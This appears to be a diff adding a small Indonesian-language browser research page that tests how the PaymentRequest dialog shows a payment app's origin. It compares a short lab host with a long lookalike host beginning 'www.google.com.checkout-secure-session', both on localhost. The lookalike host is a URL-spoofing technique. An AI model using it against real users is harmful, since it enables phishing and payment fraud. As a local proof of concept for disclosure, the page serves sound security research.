@@ -1,0 +1,24 @@
+<!doctype html>
+<html lang="id"><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex">
+<title>Payment app lab</title>
+<style>body{font:16px system-ui;max-width:680px;margin:2rem auto;padding:0 1rem}button{font:inherit;padding:.6rem 1rem;margin:.25rem 0;display:block}pre{background:#f3f3f3;color:#111;padding:1rem;white-space:pre-wrap;overflow-wrap:anywhere}</style>
+<h1>Payment app lab</h1>
+<p>Halaman uji riset. Tidak ada pembayaran asli dan tidak ada data yang dikirim ke server luar.</p>
+<p>Perlu server uji lokal di komputer yang sama: <code>node payapp-server.mjs</code> (port 8831).</p>
+<button id="ctl">1. Kontrol: host pendek</button>
+<button id="long">2. Tes: host panjang</button>
+<pre id="out"></pre>
+<script>
+const $=i=>document.getElementById(i),log=s=>{$('out').textContent+=s+'\n\n'};
+const SHORT='evil-lab.localhost';
+const LONG='www.google.com.checkout-secure-session-0123456789-abcdefghijklmnop.payments.evil-lab.localhost';
+log(navigator.userAgent);
+async function go(host){
+  log('Host asli aplikasi pembayaran:\n'+host);
+  try{
+    const r=await new PaymentRequest([{supportedMethods:'http://'+host+':8831/pay'}],{total:{label:'Total',amount:{currency:'USD',value:'1.00'}}},{requestPayerName:true}).show();
+    await r.complete('success');log('Selesai (uji).');
+  }catch(e){log('Selesai/batal: '+e.name+': '+e.message)}
+}
+$('ctl').onclick=()=>go(SHORT);$('long').onclick=()=>go(LONG);
+</script></html>
